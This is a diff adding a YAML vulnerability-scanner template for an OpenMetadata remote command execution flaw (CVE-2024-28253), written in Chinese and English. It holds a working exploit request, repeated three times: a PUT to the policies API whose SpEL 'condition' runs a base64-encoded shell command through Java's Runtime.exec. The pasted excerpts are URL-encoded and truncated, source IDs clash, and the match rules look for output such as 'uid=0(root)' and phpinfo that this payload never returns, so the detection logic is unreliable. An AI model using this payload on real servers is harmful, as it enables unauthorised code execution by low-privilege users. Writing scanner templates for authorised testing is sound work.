@@ -1,0 +1,136 @@
+Id:
+VulnIde: 'vuln-Tss-5249'
+Name: 'OpenMetadata命令执行漏洞(CVE-2024-28253)'
+CVEId: 'CVE-2024-28253'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: PUT
+    Url: '/api/v1/policies'
+    Headers: |-
+      Authorization: Bearer <non-admin JWT>
+      accept: application/json
+      Content-Type: application/json
+    PostData: |-
+      {"name":"TeamOnlyPolicy","rules":[{"name":"TeamOnlyPolicy-Rule","description":"Deny all the operations on all the resources for all outside the team hierarchy..","effect":"deny","operations":["All"],"resources":["All"],"condition":"T(java.lang.Runtime).getRuntime().exec(new java.lang.String(T(java.util.Base64).getDecoder().decode('dG91Y2ggL3RtcC9wd25lZA==')))"}]}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】OpenMetadata命令执行漏洞(CVE-2024-28253)
+  
+  【复现要点（语料节选）】
+  %3Ch2%3EOpenMetadata命令执行漏洞(CVE-2024-28253)%3C/h2%3E
+  %3Ch2%3Epoc%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPUT /api/v1/policies HTTP/1.1
+  Host: localhost:8585
+  sec-ch-ua: "Chromium";v="119", "Not?A_Brand";v="24"
+  Authorization: Bearer <non-admin JWT>
+  accept: application/json
+  Connection: close
+  Content-Type: application/json
+  Content-Length: 367
+  {"name":"TeamOnlyPolicy","rules":[{"name":"TeamOnlyPolicy-Rule","description":"Deny all the operations on all the resources for all outside the team hierarchy..","effect":"deny","operations":["All"],"resources":["All"],"condition":"T(java.lang.Runtime).getRuntime().exec(new java.lang.String(T(java.util.Base64).getDecoder().decode('dG91Y2ggL3RtcC9wd25lZA==')))"}]}
+  %3C/pre%3E
+  %3Ch2%3E漏洞来源%3C/h2%3E
+  %3Cul%3E
+  %3Cli%3E%3Ca href="https://github.com/advisories/GHSA-7vf4-x5m2-r6gr"%3Ehttps://github.com/advisories/GHSA-7vf4-x5m2-r6gr%3C/a%3E%3C/li%3E
+  %3C/ul%3E
+  ## OpenMetadata命令执行漏洞(CVE-2024-28253)
+  ## poc
+  ```
+  PUT /api/v1/policies HTTP/1.1
+  Host: localhost:8585
+  sec-ch-ua: "Chromium";v="119", "Not?A_Brand";v="24"
+  Authorization: Bearer <non-admin JWT>
+  accept: application/json
+  Connection: close
+  Content-Type: application/json
+  Content-Length: 367
+  {"name":"
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-8214）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108214
+  https://github.com/advisories/GHSA-7vf4-x5m2-r6gr
+  https://github.com/advisories/GHSA-7vf4-x5m2-r6gr%3C/a%3E%3C/li%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: OpenMetadata命令执行漏洞(CVE-2024-28253)
+    Description: |
+      【语料描述】OpenMetadata命令执行漏洞(CVE-2024-28253)
+      
+      【复现要点（语料节选）】
+      %3Ch2%3EOpenMetadata命令执行漏洞(CVE-2024-28253)%3C/h2%3E
+      %3Ch2%3Epoc%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPUT /api/v1/policies HTTP/1.1
+      Host: localhost:8585
+      sec-ch-ua: "Chromium";v="119", "Not?A_Brand";v="24"
+      Authorization: Bearer <non-admin JWT>
+      accept: application/json
+      Connection: close
+      Content-Type: application/json
+      Content-Length: 367
+      {"name":"TeamOnlyPolicy","rules":[{"name":"TeamOnlyPolicy-Rule","description":"Deny all the operations on all the resources for all outside the team hierarchy..","effect":"deny","operations":["All"],"resources":["All"],"condition":"T(java.lang.Runtime).getRuntime().exec(new java.lang.String(T(java.util.Base64).getDecoder().decode('dG91Y2ggL3RtcC9wd25lZA==')))"}]}
+      %3C/pre%3E
+      %3Ch2%3E漏洞来源%3C/h2%3E
+      %3Cul%3E
+      %3Cli%3E%3Ca href="https://github.com/advisories/GHSA-7vf4-x5m2-r6gr"%3Ehttps://github.com/advisories/GHSA-7vf4-x5m2-r6gr%3C/a%3E%3C/li%3E
+      %3C/ul%3E
+      ## OpenMetadata命令执行漏洞(CVE-2024-28253)
+      ## poc
+      ```
+      PUT /api/v1/policies HTTP/1.1
+      Host: localhost:8585
+      sec-ch-ua: "Chromium";v="119", "Not?A_Brand";v="24"
+      Authorization: Bearer <non-admin JWT>
+      accept: application/json
+      Connection: close
+      Content-Type: application/json
+      Content-Length: 367
+      {"name":"
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-8214）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-8214)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-8214). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
